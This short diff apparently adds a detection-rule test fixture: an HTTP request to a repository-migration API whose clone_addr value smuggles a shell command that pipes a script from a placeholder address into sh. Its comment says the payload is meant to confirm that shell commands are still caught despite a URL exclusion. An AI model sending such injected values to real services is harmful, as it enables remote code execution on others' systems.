@@ -1,0 +1,9 @@
+# Command injection through a migration's clone address: the URL exclusion
+# covers RFI and SSRF only, and shell commands in it are still caught.
+POST /api/v1/repos/migrate HTTP/1.1
+Host: git.example.com
+User-Agent: curl/8.11.0
+Accept: application/json
+Content-Type: application/json
+
+{"clone_addr":"https://example.com/x.git; curl http://203.0.113.9/s | sh","repo_name":"x","repo_owner":"alice"}
